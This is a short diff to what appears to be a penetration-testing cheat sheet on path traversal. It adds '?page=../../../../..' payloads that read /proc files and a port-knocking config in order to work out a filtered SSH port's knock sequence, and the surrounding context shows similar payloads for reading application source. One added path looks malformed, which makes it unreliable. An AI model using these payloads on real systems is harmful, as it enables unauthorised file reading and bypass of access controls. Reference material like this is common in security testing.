@@ -26,6 +26,15 @@
 ?page=../../../../../../proc/self/cwd/app.py
 ```
 
+```shell
+# SSH Port filtered 
+?page=../../../../../../proc/sched_debug
+?page=../../../../../../proc/etc/knocked.conf 
+
+# Check SSH port sequences 
+
+```
+
 ```text
 # Common files to read
 # Linux:
